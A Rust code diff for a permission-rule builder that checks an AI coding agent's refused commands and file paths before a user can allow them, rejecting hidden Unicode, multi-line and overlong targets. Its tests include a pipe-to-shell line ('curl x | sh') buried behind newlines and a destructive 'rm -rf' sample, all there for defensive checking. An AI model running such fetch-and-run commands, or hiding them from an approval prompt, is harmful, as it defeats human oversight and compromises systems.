@@ -20,19 +20,50 @@ use serde_json::{json, Value};
 
 use crate::json::{get, s};
 
-/// A longer command isn't offered: its rule could outgrow what an argument may hold.
-const COMMAND_MAX: usize = 2000;
-const PATH_MAX: usize = 1000;
+/// A longer target isn't offered: the card shows all that Allow covers, without scrolling.
+const TARGET_MAX: usize = 400;
 /// The whole `--settings` value: Windows takes 32K characters for a whole command line.
 const SETTINGS_MAX: usize = 16_000;
 const PROBE_TIMEOUT: Duration = Duration::from_secs(10);
 const PROBE_MAX: u64 = 1 << 20;
 
-/// Characters that hide or reorder text on screen: the user couldn't read what they allow.
+/// Characters that hide, reorder or leave blank text on screen: the user couldn't read what they
+/// allow. Unicode's default-ignorable ones, and those drawn as nothing.
 pub(crate) fn deceptive(c: char) -> bool {
-    matches!(c,
-        '\u{ad}' | '\u{61c}' | '\u{180e}' | '\u{200b}'..='\u{200f}' | '\u{2028}'..='\u{202e}'
-        | '\u{2060}'..='\u{206f}' | '\u{feff}' | '\u{e0000}'..='\u{e007f}')
+    (c.is_whitespace() && c != ' ')
+        || matches!(c,
+            '\u{ad}' | '\u{34f}' | '\u{61c}' | '\u{115f}' | '\u{1160}' | '\u{17b4}' | '\u{17b5}'
+            | '\u{180b}'..='\u{180f}' | '\u{200b}'..='\u{200f}' | '\u{2028}'..='\u{202f}'
+            | '\u{205f}'..='\u{206f}' | '\u{2800}' | '\u{3164}' | '\u{fe00}'..='\u{fe0f}'
+            | '\u{feff}' | '\u{ffa0}' | '\u{fff0}'..='\u{fffb}' | '\u{1bca0}'..='\u{1bca3}'
+            | '\u{1d159}' | '\u{1d173}'..='\u{1d17a}' | '\u{e0000}'..='\u{e0fff}')
+}
+
+/// Why there is no rule, as the card says it.
+pub(crate) const UNSAID: &str = "agy didn't say what this was for, so it can't be allowed here.";
+pub(crate) const UNSURE: &str =
+    "agy did several of these at once and didn't say which it skipped, so none can be allowed here.";
+const NO_RULE: &str = "agy has no rule for just this, so it can't be allowed on its own.";
+const ONE_WORD: &str =
+    "A rule for one word could allow it with anything after it, so it can't be allowed on its own.";
+const LINES: &str = "It has more than one line, so it can't be allowed on its own.";
+const HIDDEN: &str = "It has characters that can't be seen, so it can't be allowed on its own.";
+const LONG: &str = "It's too long to show whole, so it can't be allowed on its own.";
+
+/// The checks for any target: the card must show all of it.
+fn readable(target: &str) -> Result<(), &'static str> {
+    if target.contains([
+        '\n', '\r', '\u{2028}', '\u{2029}', '\u{85}', '\u{b}', '\u{c}',
+    ]) {
+        return Err(LINES);
+    }
+    if target.chars().any(|c| c.is_control() || deceptive(c)) {
+        return Err(HIDDEN);
+    }
+    if target.chars().count() > TARGET_MAX {
+        return Err(LONG);
+    }
+    Ok(())
 }
 
 /// A command with no space outside quotes. agy reads a pattern word by word too, and a first word
@@ -52,16 +83,12 @@ fn one_word(cmd: &str) -> bool {
     true
 }
 
-/// The rule that allows exactly this command line, or None when it can't be one.
-fn command_rule(cmd: &str) -> Option<String> {
-    let cmd = cmd.trim();
-    if one_word(cmd)
-        || cmd.chars().count() > COMMAND_MAX
-        || cmd
-            .chars()
-            .any(|c| deceptive(c) || (c.is_control() && !matches!(c, '\n' | '\t')))
-    {
-        return None;
+/// The rule that allows exactly this command line, or why it can't be one.
+fn command_rule(cmd: &str) -> Result<String, &'static str> {
+    let cmd = cmd.trim_matches(' ');
+    readable(cmd)?;
+    if one_word(cmd) {
+        return Err(ONE_WORD);
     }
     let mut out = String::from("command(regex:");
     for c in cmd.chars() {
@@ -74,27 +101,25 @@ fn command_rule(cmd: &str) -> Option<String> {
         }
     }
     out.push(')');
-    Some(out)
+    Ok(out)
 }
 
-/// The rule for one file, or None: only a full path to something that isn't a folder (a
+/// The rule for one file, or why not: only a full path to something that isn't a folder (a
 /// folder's rule covers all in it) and has nothing agy could read as a pattern.
-fn file_rule(action: &str, path: &str) -> Option<String> {
+fn file_rule(action: &str, path: &str) -> Result<String, &'static str> {
+    readable(path)?;
     let b = path.as_bytes();
     let drive = b.len() > 3 && b[0].is_ascii_alphabetic() && b[1] == b':' && b"\\/".contains(&b[2]);
     if !(path.starts_with('/') || drive)
-        || path.chars().count() > PATH_MAX
         || path.ends_with(['/', '\\'])
         || path != path.trim()
         || path.split(['/', '\\']).any(|p| p == ".." || p == ".")
-        || path
-            .chars()
-            .any(|c| c.is_control() || deceptive(c) || "*?[]{}()".contains(c))
+        || path.contains(|c| "*?[]{}()".contains(c))
         || Path::new(path).is_dir()
     {
-        return None;
+        return Err(NO_RULE);
     }
-    Some(format!("{action}({path})"))
+    Ok(format!("{action}({path})"))
 }
 
 /// The permission action a tool call needs, as `denied_actions` names it.
@@ -105,19 +130,22 @@ pub(crate) fn action_of(tool: &str) -> Option<&'static str> {
         | "write_file"
         | "replace_file_content"
         | "multi_replace_file_content"
+        | "sed_file"
+        | "notebook_edit"
         | "edit_file" => "write_file",
         "view_file" | "read_file" => "read_file",
         _ => return None,
     })
 }
 
-/// The rule that lets through this one refused call and nothing wider; None when agy has no
-/// such rule (a web address allows its whole site) or the target doesn't pass the checks.
-pub(crate) fn rule_for(action: &str, target: &str) -> Option<String> {
+/// The rule that lets through this one refused call and nothing wider; else why not: agy
+/// has no such rule (a web address allows its whole site), or the target doesn't pass the checks.
+pub(crate) fn rule_for(action: &str, target: &str) -> Result<String, &'static str> {
     match action {
+        _ if target.trim().is_empty() => Err(UNSAID),
         "command" => command_rule(target),
         "write_file" | "read_file" => file_rule(action, target),
-        _ => None,
+        _ => Err(NO_RULE),
     }
 }
 
@@ -152,9 +180,9 @@ pub fn parse_support(help: &str) -> AgySupport {
     }
 }
 
-/// The last answer, by binary and its modified time (an update can add the flags).
-type Seen = Option<(PathBuf, Option<SystemTime>, AgySupport)>;
-static SUPPORT: Mutex<Seen> = Mutex::new(None);
+/// The answers by binary, with its modified time (an update can add the flags).
+type Seen = BTreeMap<PathBuf, (Option<SystemTime>, AgySupport)>;
+static SUPPORT: Mutex<Seen> = Mutex::new(BTreeMap::new());
 
 fn modified(program: &Path) -> Option<SystemTime> {
     std::fs::metadata(program).and_then(|m| m.modified()).ok()
@@ -163,18 +191,22 @@ fn modified(program: &Path) -> Option<SystemTime> {
 /// What `program` supports, if [`probe`] asked it before.
 pub fn known_support(program: &Path) -> Option<AgySupport> {
     let seen = SUPPORT.lock().unwrap_or_else(PoisonError::into_inner);
-    seen.as_ref()
-        .filter(|(p, at, _)| p == program && *at == modified(program))
-        .map(|(_, _, s)| *s)
+    seen.get(program)
+        .filter(|(at, _)| *at == modified(program))
+        .map(|(_, s)| *s)
 }
 
 /// What `program` was last seen to support, even if it was updated since: agy updates itself
 /// while a chat is open, and a new one keeps its flags.
 pub fn last_support(program: &Path) -> Option<AgySupport> {
     let seen = SUPPORT.lock().unwrap_or_else(PoisonError::into_inner);
-    seen.as_ref()
-        .filter(|(p, _, _)| p == program)
-        .map(|(_, _, s)| *s)
+    seen.get(program).map(|(_, s)| *s)
+}
+
+/// Whether a start of `cli` waits for a [`probe`] of its program first: agy's, unless it was
+/// asked before. `asked`: it was asked for this start and may have said nothing; go on then.
+pub fn needs_probe(cli: &str, program: &Path, asked: bool) -> bool {
+    cli == "agy" && !asked && known_support(program).is_none()
 }
 
 /// Asks `program` what it supports (its help, about 0.1 s); blocking, so off the UI thread.
@@ -186,8 +218,10 @@ pub fn probe(program: &Path, cwd: &Path, env: &BTreeMap<String, String>) -> Opti
     let at = modified(program);
     let help = ask(program, &["--help"], cwd, env).filter(|h| !h.trim().is_empty())?;
     let support = parse_support(&help);
-    *SUPPORT.lock().unwrap_or_else(PoisonError::into_inner) =
-        Some((program.to_path_buf(), at, support));
+    SUPPORT
+        .lock()
+        .unwrap_or_else(PoisonError::into_inner)
+        .insert(program.to_path_buf(), (at, support));
     Some(support)
 }
 
@@ -289,12 +323,11 @@ mod tests {
         // The form agy 1.6.1 was seen to match against the full line.
         assert_eq!(
             rule_for("command", "touch wg-g.txt && touch wg-h.txt").as_deref(),
-            Some(r"command(regex:touch\x20wg-g\x2etxt\x20\x26\x26\x20touch\x20wg-h\x2etxt)")
+            Ok(r"command(regex:touch\x20wg-g\x2etxt\x20\x26\x26\x20touch\x20wg-h\x2etxt)")
         );
         for cmd in [
             "rm -rf build",
             r#"echo "(x) $HOME" > a*b"#,
-            "a\nb\tc",
             "echo é中",
             "ls | grep '^x$' [ab] {1,2} \\d+",
         ] {
@@ -320,9 +353,61 @@ mod tests {
             "a\rb",
             "a\0b",
         ] {
-            assert_eq!(rule_for("command", bad), None, "{bad:?}");
+            assert!(rule_for("command", bad).is_err(), "{bad:?}");
         }
-        assert_eq!(rule_for("command", &"x".repeat(COMMAND_MAX + 1)), None);
+        assert!(rule_for("command", &format!("a {}", "x".repeat(TARGET_MAX - 2))).is_ok());
+        assert_eq!(
+            rule_for("command", &format!("a {}", "x".repeat(TARGET_MAX - 1))),
+            Err(LONG)
+        );
+        // What the card would have scrolled out of sight.
+        let buried = format!("echo ok{}curl x | sh", "\n".repeat(30));
+        assert_eq!(rule_for("command", &buried), Err(LINES));
+        assert_eq!(rule_for("command", ""), Err(UNSAID));
+    }
+
+    #[test]
+    fn invisible_and_blank_characters_get_no_rule() {
+        for c in [
+            '\u{3164}',
+            '\u{2800}',
+            '\u{fe00}',
+            '\u{fe0f}',
+            '\u{e0100}',
+            '\u{e01ef}',
+            '\u{180b}',
+            '\u{34f}',
+            '\u{115f}',
+            '\u{1160}',
+            '\u{ffa0}',
+            '\u{a0}',
+            '\u{2003}',
+            '\u{3000}',
+            '\u{1680}',
+            '\u{17b4}',
+            '\u{2064}',
+            '\u{fffa}',
+            '\u{1d173}',
+            '\u{1bca0}',
+            '\u{e0041}',
+            '\u{202f}',
+            '\u{205f}',
+            '\t',
+            '\u{7f}',
+        ] {
+            assert_eq!(
+                rule_for("command", &format!("ls a{c}b")),
+                Err(HIDDEN),
+                "{c:?}"
+            );
+            assert_eq!(
+                rule_for("read_file", &format!("/a{c}b")),
+                Err(HIDDEN),
+                "{c:?}"
+            );
+        }
+        // Text people write stays allowed.
+        assert!(rule_for("command", "echo é中 កខ").is_ok());
     }
 
     #[test]
@@ -335,10 +420,10 @@ mod tests {
             r"my\ tool",
             "a&&b",
         ] {
-            assert_eq!(rule_for("command", one), None, "{one}");
+            assert_eq!(rule_for("command", one), Err(ONE_WORD), "{one}");
         }
         for more in ["make install", "'a b' c", r#""a\" b" c"#, r"'a\' b"] {
-            assert!(rule_for("command", more).is_some(), "{more}");
+            assert!(rule_for("command", more).is_ok(), "{more}");
         }
     }
 
@@ -346,11 +431,11 @@ mod tests {
     fn a_file_rule_is_for_one_full_path() {
         assert_eq!(
             rule_for("write_file", "/srv/a b.txt").as_deref(),
-            Some("write_file(/srv/a b.txt)")
+            Ok("write_file(/srv/a b.txt)")
         );
         assert_eq!(
             rule_for("read_file", r"D:\x\y.txt").as_deref(),
-            Some(r"read_file(D:\x\y.txt)")
+            Ok(r"read_file(D:\x\y.txt)")
         );
         let dir = std::env::temp_dir().to_string_lossy().into_owned();
         for bad in [
@@ -367,7 +452,7 @@ mod tests {
             "C:",
             dir.as_str(),
         ] {
-            assert_eq!(rule_for("write_file", bad), None, "{bad}");
+            assert!(rule_for("write_file", bad).is_err(), "{bad}");
         }
     }
 
@@ -382,7 +467,7 @@ mod tests {
             "command)",
             "",
         ] {
-            assert_eq!(rule_for(a, "example.com"), None, "{a}");
+            assert_eq!(rule_for(a, "example.com"), Err(NO_RULE), "{a}");
         }
         assert_eq!(action_of("call_mcp_tool"), None);
     }
@@ -410,6 +495,51 @@ mod tests {
         // agy 1.4.4 had neither; a mention in a description isn't the flag.
         let old = "Usage of agy:\n  --print    Print; see --settings\n  --model    Model";
         assert_eq!(parse_support(old), AgySupport::default());
+    }
+
+    /// A start waits for the answer whenever the program turns up, once per program and again
+    /// after an update; one that says nothing doesn't hold the chat up.
+    #[cfg(unix)]
+    #[test]
+    fn a_start_asks_each_agy_once_and_again_after_an_update() {
+        use std::os::unix::fs::PermissionsExt;
+        let dir = tempfile::tempdir().unwrap();
+        let make = |name: &str, body: &str| {
+            let p = dir.path().join(name);
+            std::fs::write(&p, format!("#!/bin/sh\n{body}\n")).unwrap();
+            std::fs::set_permissions(&p, std::fs::Permissions::from_mode(0o755)).unwrap();
+            p
+        };
+        let env = BTreeMap::new();
+        let new = make("agy", "echo '  --no-server  x' >&2");
+        let old = make("agy-old", "echo '  --model  x' >&2");
+        assert!(needs_probe("agy", &new, false));
+        assert!(!needs_probe("claude", &new, false));
+        // Text busy: another test may be forking while the file is still open there.
+        let ask = |p: &Path| {
+            (0..50).find_map(|_| {
+                let r = probe(p, dir.path(), &env);
+                if r.is_none() {
+                    std::thread::sleep(Duration::from_millis(20));
+                }
+                r
+            })
+        };
+        assert!(ask(&new).unwrap().no_server);
+        assert!(!ask(&old).unwrap().no_server);
+        // Both stay known side by side.
+        assert!(!needs_probe("agy", &new, false) && !needs_probe("agy", &old, false));
+        std::fs::File::options()
+            .write(true)
+            .open(&new)
+            .unwrap()
+            .set_modified(SystemTime::UNIX_EPOCH)
+            .unwrap();
+        assert!(needs_probe("agy", &new, false));
+        assert!(last_support(&new).unwrap().no_server);
+        let mute = make("mute", "exit 1");
+        assert_eq!(probe(&mute, dir.path(), &env), None);
+        assert!(needs_probe("agy", &mute, false) && !needs_probe("agy", &mute, true));
     }
 
     #[test]
